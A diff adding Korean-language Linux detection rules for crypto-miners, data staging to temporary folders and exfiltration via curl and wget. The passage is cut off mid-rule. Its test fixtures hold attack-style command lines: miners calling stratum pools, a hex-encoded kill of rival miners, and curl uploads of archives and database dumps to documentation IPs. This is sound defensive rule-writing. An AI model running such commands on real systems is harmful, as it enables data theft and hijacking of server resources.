@@ -1,0 +1,1278 @@
+# 리눅스 채굴 악성코드, 데이터 유출 준비·전송, 파괴·암호화(랜섬웨어) 행위
+# 직접 작성한 SelS 규칙 (공개 자료: MITRE ATT&CK, 리눅스 man 페이지). 다른 규칙 저장소를 베끼지 않음.
+# 시험용 명령줄은 문서용 IP·축약된 내용으로, 실제로 동작하는 공격 명령이 아님.
+area: linux
+defaults:
+  logsource: {product: linux, category: process_creation}
+  tags: []
+rules:
+- key: lnx-miner-stratum-url
+  title: 암호화폐 채굴 풀 접속 주소(stratum) 사용
+  description: 명령줄에 stratum+tcp:// 같은 채굴 풀 접속 주소가 들어 있다. 서버 자원을 몰래 써서 암호화폐를 캐는 채굴 악성코드의 확실한 표시다.
+  level: critical
+  tags: [attack.impact, attack.t1496]
+  detection:
+    sel:
+      CommandLine|contains: ['stratum+tcp://', 'stratum+ssl://', 'stratum+tls://', 'stratum2+tcp://', 'stratum1+tcp://']
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706007.001:8001): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8001 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm=".x" exe="/tmp/.x" key="exec"
+        type=EXECVE msg=audit(1764706007.001:8001): argc=5 a0="/tmp/.x" a1="-o" a2="stratum+tcp://pool.example.test:3333" a3="-u" a4="x"
+        type=CWD msg=audit(1764706007.001:8001): cwd="/root"
+        type=PATH msg=audit(1764706007.001:8001): item=0 name="/tmp/.x" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706007.001:8001):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706014.002:8002): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8002 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="k" exe="/dev/shm/k" key="exec"
+        type=EXECVE msg=audit(1764706014.002:8002): argc=3 a0="/dev/shm/k" a1="-o" a2="stratum+ssl://198.51.100.7:443"
+        type=CWD msg=audit(1764706014.002:8002): cwd="/var/www/html"
+        type=PATH msg=audit(1764706014.002:8002): item=0 name="/dev/shm/k" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706014.002:8002):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706021.003:8003): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8003 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="curl" exe="/usr/bin/curl" key="exec"
+        type=EXECVE msg=audit(1764706021.003:8003): argc=3 a0="curl" a1="-s" a2="https://pool.example.test/api/stats"
+        type=CWD msg=audit(1764706021.003:8003): cwd="/root"
+        type=PATH msg=audit(1764706021.003:8003): item=0 name="/usr/bin/curl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706021.003:8003):
+- key: lnx-miner-donate-level
+  title: 채굴 프로그램 전용 옵션(--donate-level) 사용
+  description: XMRig 계열 채굴 프로그램에만 있는 --donate-level 옵션이 쓰였다. 이름을 바꿔 숨긴 채굴기도 이 옵션으로 드러난다.
+  level: high
+  tags: [attack.impact, attack.t1496]
+  detection:
+    sel:
+      CommandLine|contains: [--donate-level, --donate-over-proxy]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706028.004:8004): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8004 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemd-helper" exe="/var/tmp/systemd-helper" key="exec"
+        type=EXECVE msg=audit(1764706028.004:8004): argc=5 a0="/var/tmp/systemd-helper" a1="--donate-level" a2="1" a3="-o" a4="203.0.113.5:80"
+        type=CWD msg=audit(1764706028.004:8004): cwd="/root"
+        type=PATH msg=audit(1764706028.004:8004): item=0 name="/var/tmp/systemd-helper" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706028.004:8004):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706035.005:8005): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8005 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="systemd-helper" exe="/usr/lib/systemd/systemd-helper" key="exec"
+        type=EXECVE msg=audit(1764706035.005:8005): argc=3 a0="/usr/lib/systemd/systemd-helper" a1="--log-level" a2="1"
+        type=CWD msg=audit(1764706035.005:8005): cwd="/root"
+        type=PATH msg=audit(1764706035.005:8005): item=0 name="/usr/lib/systemd/systemd-helper" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706035.005:8005):
+- key: lnx-miner-xmrig-args
+  title: 채굴 프로그램 특유의 실행 옵션
+  description: --cpu-max-threads-hint, --randomx-, -a rx/0, --coin monero 같은 채굴 프로그램 고유 옵션이 쓰였다. 서버 CPU 를 채굴에 쓰고 있다는 뜻이다.
+  level: high
+  tags: [attack.impact, attack.t1496]
+  detection:
+    sel:
+      CommandLine|contains: [--cpu-max-threads-hint, --randomx-, --algo=rx/, --algo rx/, -a rx/, --coin=monero, --coin monero, cryptonight, --nicehash, --max-cpu-usage, --cpu-priority]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706042.006:8006): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8006 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="sshd" exe="/tmp/.s/sshd" key="exec"
+        type=EXECVE msg=audit(1764706042.006:8006): argc=4 a0="./sshd" a1="-a" a2="rx/0" a3="--cpu-max-threads-hint=90"
+        type=CWD msg=audit(1764706042.006:8006): cwd="/tmp/.s"
+        type=PATH msg=audit(1764706042.006:8006): item=0 name="/tmp/.s/sshd" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706042.006:8006):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706049.007:8007): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8007 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xmrig" exe="/opt/xmrig/xmrig" key="exec"
+        type=EXECVE msg=audit(1764706049.007:8007): argc=5 a0="/opt/xmrig/xmrig" a1="--coin" a2="monero" a3="-o" a4="203.0.113.5:3333"
+        type=CWD msg=audit(1764706049.007:8007): cwd="/root"
+        type=PATH msg=audit(1764706049.007:8007): item=0 name="/opt/xmrig/xmrig" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706049.007:8007):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706056.008:8008): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8008 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="ffmpeg" exe="/usr/bin/ffmpeg" key="exec"
+        type=EXECVE msg=audit(1764706056.008:8008): argc=6 a0="ffmpeg" a1="-threads" a2="4" a3="-i" a4="in.mp4" a5="out.webm"
+        type=CWD msg=audit(1764706056.008:8008): cwd="/root"
+        type=PATH msg=audit(1764706056.008:8008): item=0 name="/usr/bin/ffmpeg" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706056.008:8008):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706063.009:8009): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8009 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="nice" exe="/usr/bin/nice" key="exec"
+        type=EXECVE msg=audit(1764706063.009:8009): argc=5 a0="nice" a1="-n" a2="19" a3="make" a4="-j4"
+        type=CWD msg=audit(1764706063.009:8009): cwd="/srv/build"
+        type=PATH msg=audit(1764706063.009:8009): item=0 name="/usr/bin/nice" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706063.009:8009):
+- key: lnx-miner-binary-name
+  title: 알려진 채굴 프로그램 이름으로 실행
+  description: xmrig, kdevtmpfsi, kinsing, minerd 같은 잘 알려진 채굴 프로그램 이름의 파일이 실행됐다.
+  level: high
+  tags: [attack.impact, attack.t1496]
+  detection:
+    sel:
+      Image|endswith: [/xmrig, /kdevtmpfsi, /kinsing, /minerd, /cpuminer, /xmr-stak, /nbminer, /t-rex, /lolminer, /phoenixminer, /ethminer, /nanominer, /srbminer, /teamredminer, /xmrig-notls]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706070.010:8010): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8010 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kdevtmpfsi" exe="/tmp/kdevtmpfsi" key="exec"
+        type=EXECVE msg=audit(1764706070.010:8010): argc=1 a0="/tmp/kdevtmpfsi"
+        type=CWD msg=audit(1764706070.010:8010): cwd="/root"
+        type=PATH msg=audit(1764706070.010:8010): item=0 name="/tmp/kdevtmpfsi" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706070.010:8010):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706077.011:8011): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8011 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="xmrig" exe="/opt/xmrig/xmrig" key="exec"
+        type=EXECVE msg=audit(1764706077.011:8011): argc=3 a0="/opt/xmrig/xmrig" a1="-c" a2="config.json"
+        type=CWD msg=audit(1764706077.011:8011): cwd="/root"
+        type=PATH msg=audit(1764706077.011:8011): item=0 name="/opt/xmrig/xmrig" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706077.011:8011):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706084.012:8012): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8012 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="top" exe="/usr/bin/top" key="exec"
+        type=EXECVE msg=audit(1764706084.012:8012): argc=2 a0="/usr/bin/top" a1="-bn1"
+        type=CWD msg=audit(1764706084.012:8012): cwd="/root"
+        type=PATH msg=audit(1764706084.012:8012): item=0 name="/usr/bin/top" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706084.012:8012):
+- key: lnx-kill-competing-miners
+  title: 다른 채굴 프로그램을 찾아 강제 종료
+  description: pkill/killall/kill 로 xmrig·kinsing 같은 다른 채굴 프로그램을 죽였다. 새로 들어온 채굴 악성코드가 경쟁자를 없애고 CPU 를 독차지하려는 전형적인 행동이다.
+  level: high
+  tags: [attack.impact, attack.t1496, attack.t1489]
+  detection:
+    sel:
+      CommandLine|contains: [pkill, killall, kill -9, xargs kill, kill -s 9]
+    sel_m:
+      CommandLine|contains: [xmrig, kdevtmpfsi, kinsing, minerd, cpuminer, xmr-stak, nbminer, t-rex, lolminer, phoenixminer, ethminer, nanominer, srbminer, teamredminer, xmrig-notls,
+        stratum, cryptonight]
+    condition: sel and sel_m
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706091.013:8013): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8013 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="pkill" exe="/usr/bin/pkill" key="exec"
+        type=EXECVE msg=audit(1764706091.013:8013): argc=3 a0="pkill" a1="-f" a2="kdevtmpfsi"
+        type=CWD msg=audit(1764706091.013:8013): cwd="/root"
+        type=PATH msg=audit(1764706091.013:8013): item=0 name="/usr/bin/pkill" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706091.013:8013):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706098.014:8014): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8014 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706098.014:8014): argc=3 a0="sh" a1="-c" a2=707320617578207C2067726570202D762067726570207C206772657020786D726967207C2061776B20277B7072696E742024327D27207C207861726773206B696C6C202D39
+        type=CWD msg=audit(1764706098.014:8014): cwd="/root"
+        type=PATH msg=audit(1764706098.014:8014): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706098.014:8014):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706105.015:8015): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8015 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="pkill" exe="/usr/bin/pkill" key="exec"
+        type=EXECVE msg=audit(1764706105.015:8015): argc=3 a0="pkill" a1="-f" a2="gunicorn"
+        type=CWD msg=audit(1764706105.015:8015): cwd="/root"
+        type=PATH msg=audit(1764706105.015:8015): item=0 name="/usr/bin/pkill" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706105.015:8015):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706112.016:8016): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8016 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="dash" exe="/usr/bin/dash" key="exec"
+        type=EXECVE msg=audit(1764706112.016:8016): argc=3 a0="sh" a1="-c" a2=707320617578207C206772657020786D726967
+        type=CWD msg=audit(1764706112.016:8016): cwd="/root"
+        type=PATH msg=audit(1764706112.016:8016): item=0 name="/usr/bin/dash" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706112.016:8016):
+- key: lnx-msr-module-for-mining
+  title: CPU 특수 레지스터(MSR) 모듈 적재·변경
+  description: modprobe msr 또는 wrmsr 로 CPU 특수 레지스터를 바꿨다. XMRig 같은 채굴기가 채굴 속도를 높일 때 하는 작업으로 일반 서버 운영에서는 거의 없다.
+  level: medium
+  tags: [attack.impact, attack.t1496]
+  falsepositives: [CPU 성능 조정 도구]
+  detection:
+    sel:
+    - {CommandLine|re: '^(?:\S*/)?(?:modprobe)(?=\s|$)(?:\s+-\w+)*\s+msr(?:\s|$)'}
+    - {CommandLine|re: '^(?:\S*/)?(?:wrmsr)(?=\s|$)'}
+    condition: sel
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706119.017:8017): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8017 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kmod" exe="/usr/bin/kmod" key="exec"
+        type=EXECVE msg=audit(1764706119.017:8017): argc=3 a0="modprobe" a1="msr" a2="allow_writes=on"
+        type=CWD msg=audit(1764706119.017:8017): cwd="/root"
+        type=PATH msg=audit(1764706119.017:8017): item=0 name="/usr/bin/kmod" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706119.017:8017):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706126.018:8018): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8018 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="wrmsr" exe="/usr/bin/wrmsr" key="exec"
+        type=EXECVE msg=audit(1764706126.018:8018): argc=4 a0="wrmsr" a1="-a" a2="0x1a4" a3="0xf"
+        type=CWD msg=audit(1764706126.018:8018): cwd="/root"
+        type=PATH msg=audit(1764706126.018:8018): item=0 name="/usr/bin/wrmsr" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706126.018:8018):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706133.019:8019): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8019 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="kmod" exe="/usr/bin/kmod" key="exec"
+        type=EXECVE msg=audit(1764706133.019:8019): argc=2 a0="modprobe" a1="br_netfilter"
+        type=CWD msg=audit(1764706133.019:8019): cwd="/root"
+        type=PATH msg=audit(1764706133.019:8019): item=0 name="/usr/bin/kmod" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706133.019:8019):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706140.020:8020): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8020 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="rdmsr" exe="/usr/bin/rdmsr" key="exec"
+        type=EXECVE msg=audit(1764706140.020:8020): argc=2 a0="rdmsr" a1="0x1a0"
+        type=CWD msg=audit(1764706140.020:8020): cwd="/root"
+        type=PATH msg=audit(1764706140.020:8020): item=0 name="/usr/bin/rdmsr" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706140.020:8020):
+- key: lnx-archive-data-to-tmp
+  title: 중요 폴더를 임시 폴더에 압축
+  description: tar/zip/7z 로 /var/www, /home, /etc, DB 폴더 같은 중요 데이터를 /tmp, /dev/shm 등에 압축했다. 빼돌리기 전에 한 파일로 묶는 단계일 수 있다. (정상 백업은 보통 백업 전용 폴더에 저장)
+  level: medium
+  tags: [attack.collection, attack.t1560.001]
+  falsepositives: [임시 폴더를 거치는 백업 스크립트]
+  detection:
+    sel:
+      Image|endswith: [/tar, /zip, /7z, /7za, /rar, /gzip]
+      CommandLine|contains: [/var/www, /home, /root, /etc, /srv, /var/lib/mysql, /var/lib/postgresql, /opt]
+    sel_t: {CommandLine|re: '\s(?:-f\s*|-cf\s*|-czf\s*|-cjf\s*|-cJf\s*|-zcf\s*|-r\s+|a\s+)?/(?:tmp|dev/shm|var/tmp)/\S+\.(?:tar|tgz|gz|zip|7z|rar|bz2|xz)'}
+    filter_x: {CommandLine|re: '^(?:\S*/)?tar\s+-?[a-zA-Z]*x'}
+    condition: sel and sel_t and not filter_x
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706147.021:8021): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8021 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="tar" exe="/usr/bin/tar" key="exec"
+        type=EXECVE msg=audit(1764706147.021:8021): argc=4 a0="tar" a1="czf" a2="/tmp/.w.tgz" a3="/var/www/html"
+        type=CWD msg=audit(1764706147.021:8021): cwd="/root"
+        type=PATH msg=audit(1764706147.021:8021): item=0 name="/usr/bin/tar" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706147.021:8021):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706154.022:8022): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8022 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="zip" exe="/usr/bin/zip" key="exec"
+        type=EXECVE msg=audit(1764706154.022:8022): argc=4 a0="zip" a1="-r" a2="/dev/shm/h.zip" a3="/home"
+        type=CWD msg=audit(1764706154.022:8022): cwd="/var/www/html"
+        type=PATH msg=audit(1764706154.022:8022): item=0 name="/usr/bin/zip" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706154.022:8022):
+    - {syslog: 'Dec  2 10:00:00 web01 sudo[4100]:   bob : TTY=pts/0 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/tar -cf /var/tmp/e.tar /etc'}
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706161.023:8023): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8023 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="tar" exe="/usr/bin/tar" key="exec"
+        type=EXECVE msg=audit(1764706161.023:8023): argc=4 a0="tar" a1="czf" a2="/backup/www-20261204.tgz" a3="/var/www"
+        type=CWD msg=audit(1764706161.023:8023): cwd="/root"
+        type=PATH msg=audit(1764706161.023:8023): item=0 name="/usr/bin/tar" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706161.023:8023):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706168.024:8024): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8024 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="tar" exe="/usr/bin/tar" key="exec"
+        type=EXECVE msg=audit(1764706168.024:8024): argc=5 a0="tar" a1="xzf" a2="/tmp/app.tar.gz" a3="-C" a4="/opt/app"
+        type=CWD msg=audit(1764706168.024:8024): cwd="/root"
+        type=PATH msg=audit(1764706168.024:8024): item=0 name="/usr/bin/tar" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706168.024:8024):
+- key: lnx-curl-upload-archive
+  title: curl 로 압축·DB 덤프 파일을 외부로 업로드
+  description: curl -T / --upload-file / -F file=@ / --data-binary @ 로 .sql·.tar·.zip 같은 압축·덤프 파일을 전송했다. 데이터 유출 단계일 수 있다.
+  level: medium
+  tags: [attack.exfiltration, attack.t1048]
+  falsepositives: [FTP/WebDAV 로 백업을 올리는 스크립트]
+  detection:
+    sel:
+      Image|endswith: /curl
+      CommandLine|contains: [' -T ', --upload-file, =@, ' -F ', --data-binary @, -d @]
+    sel_x:
+      CommandLine|contains: [.sql, .tar, .tgz, .zip, .7z, .dump, .gz, .rar, .bz2, .xz, .bak]
+    condition: sel and sel_x
+  tests:
+    match:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706175.025:8025): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8025 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="curl" exe="/usr/bin/curl" key="exec"
+        type=EXECVE msg=audit(1764706175.025:8025): argc=4 a0="curl" a1="-T" a2="/tmp/.w.tgz" a3="ftp://203.0.113.5/"
+        type=CWD msg=audit(1764706175.025:8025): cwd="/root"
+        type=PATH msg=audit(1764706175.025:8025): item=0 name="/usr/bin/curl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706175.025:8025):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706182.026:8026): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8026 auid=4294967295 uid=33 gid=33 euid=33 suid=33 fsuid=33 egid=33 sgid=33 fsgid=33 tty=(none) ses=4294967295 comm="curl" exe="/usr/bin/curl" key="exec"
+        type=EXECVE msg=audit(1764706182.026:8026): argc=4 a0="curl" a1="-F" a2="f=@/tmp/db.sql" a3="http://198.51.100.7/u"
+        type=CWD msg=audit(1764706182.026:8026): cwd="/var/www/html"
+        type=PATH msg=audit(1764706182.026:8026): item=0 name="/usr/bin/curl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706182.026:8026):
+    nomatch:
+    - audit: |-
+        type=SYSCALL msg=audit(1764706189.027:8027): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8027 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="curl" exe="/usr/bin/curl" key="exec"
+        type=EXECVE msg=audit(1764706189.027:8027): argc=4 a0="curl" a1="-F" a2="file=@/var/log/report.csv" a3="https://intranet.example.com/upload"
+        type=CWD msg=audit(1764706189.027:8027): cwd="/root"
+        type=PATH msg=audit(1764706189.027:8027): item=0 name="/usr/bin/curl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706189.027:8027):
+    - audit: |-
+        type=SYSCALL msg=audit(1764706196.028:8028): arch=c000003e syscall=59 success=yes exit=0 a0=55d8c2a0 a1=55d8c2b0 a2=55d8c2c0 a3=0 items=2 ppid=1200 pid=8028 auid=1000 uid=0 gid=0 euid=0 suid=0 fsuid=0 egid=0 sgid=0 fsgid=0 tty=pts0 ses=4 comm="curl" exe="/usr/bin/curl" key="exec"
+        type=EXECVE msg=audit(1764706196.028:8028): argc=3 a0="curl" a1="-O" a2="https://dl.example.com/app.tar.gz"
+        type=CWD msg=audit(1764706196.028:8028): cwd="/root"
+        type=PATH msg=audit(1764706196.028:8028): item=0 name="/usr/bin/curl" inode=1311 dev=08:01 mode=0100755 ouid=0 ogid=0 rdev=00:00 nametype=NORMAL
+        type=EOE msg=audit(1764706196.028:8028):
+- key: lnx-wget-post-file
+  title: wget 으로 파일 내용을 외부에 전송 (--post-file)
+  description: wget --post-file 로 파일 내용을 원격 서버로 보냈다. 다운로드 도구를 거꾸로 써서 자료를 빼내는 방법이다.
+  level: high
+  tags: [attack.exfiltration, attack.t1048]
+  detection:
+    sel:
+      Image|endswith: /wget
+      CommandLine|contains: [--post-file, --body-file]
+    condition: sel
+  tests:
+    match:
+    - audit: |-
